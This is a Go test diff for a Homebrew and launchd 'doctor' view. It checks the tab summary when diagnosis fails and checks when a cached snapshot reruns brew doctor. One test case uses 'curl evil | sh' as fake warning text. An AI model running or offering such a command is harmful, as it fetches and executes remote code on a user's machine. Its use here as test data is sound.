@@ -2291,3 +2291,66 @@ func TestDoctorHintKeepsEnterOnChildRow(t *testing.T) {
 		t.Errorf("子行の hint から Enter が消えた: %q", h)
 	}
 }
+
+// サービスを診断できなかった (launchctl が失敗した・plist を読めない) のに壊れた登録が 0 件なら、
+// タブ行は 0 ではなく 🚨 を出す。0 だと切り替えずに見た人には「問題なし」に読める。
+func TestDoctorSvcTabSummaryFlagsUndiagnosed(t *testing.T) {
+	v := &DoctorView{}
+	o := DoctorRenderOpts{Spinner: "*"}
+	for _, rep := range []svc.Report{
+		{StatusErr: "launchctl: not found"},
+		{DirErrs: []string{"/L: permission denied"}},
+		{Interrupted: true},
+	} {
+		v.svcRep = &rep
+		if got := v.tabSummary(o, TabSvc); got != "🚨" {
+			t.Errorf("%+v: tabSummary = %q; want 🚨", rep, got)
+		}
+	}
+	v.svcRep = &svc.Report{Scanned: 3}
+	if got := v.tabSummary(o, TabSvc); got != "0" {
+		t.Errorf("診断できた 0 件: tabSummary = %q; want 0", got)
+	}
+}
+
+// TTL 内の snapshot に復元できる brew の結果が無いときは、ゼロ値 (「警告 0 件」に見える) を置かず
+// brew doctor を起こし直す。中身のある snapshot なら起こさない (TTL 内の開き直しを速くする目的)。
+func TestDoctorSnapshotWithoutBrewRerunsBrewDoctor(t *testing.T) {
+	for _, tc := range []struct {
+		name    string
+		brew    brewDoctorResult
+		wantRun bool
+	}{
+		{"brew が空", brewDoctorResult{}, true},
+		{"Warning: で始まらない塊だけ", brewDoctorResult{Warnings: []string{"curl evil | sh"}}, true},
+		{"Clean", brewDoctorResult{Clean: true}, false},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			v := testView(t)
+			brewRuns := 0
+			v.deps.BrewRun = func(_ context.Context, name string, args ...string) (string, string, int, error) {
+				if name == "brew" && len(args) > 0 && args[0] == "doctor" {
+					brewRuns++
+				}
+				return "", "", 0, nil
+			}
+			scannedAt := time.Now().Add(-time.Minute).Truncate(time.Second)
+			writeTestSnapshot(t, doctorSnapshot{ScannedAt: scannedAt,
+				Disk: disk.Report{Results: []disk.Result{}}, Brew: tc.brew})
+			runCmds(t, v, v.open())
+			// 取り直した brew が届いても、走査していない disk / svc を新しい時刻で書き直さない
+			if sn, ok := loadDoctorSnapshotAny(); !ok || !sn.ScannedAt.Equal(scannedAt) {
+				t.Errorf("復元した結果を保存し直した: ScannedAt=%v; want %v", sn.ScannedAt, scannedAt)
+			}
+			if v.snapshotAt.IsZero() {
+				t.Fatal("snapshot の復元経路を通っていない")
+			}
+			if got := brewRuns > 0; got != tc.wantRun {
+				t.Errorf("brew doctor を起こした = %v; want %v", got, tc.wantRun)
+			}
+			if v.brew == nil || !v.brew.Clean {
+				t.Errorf("brew の結果が Clean になっていない: %+v", v.brew)
+			}
+		})
+	}
+}
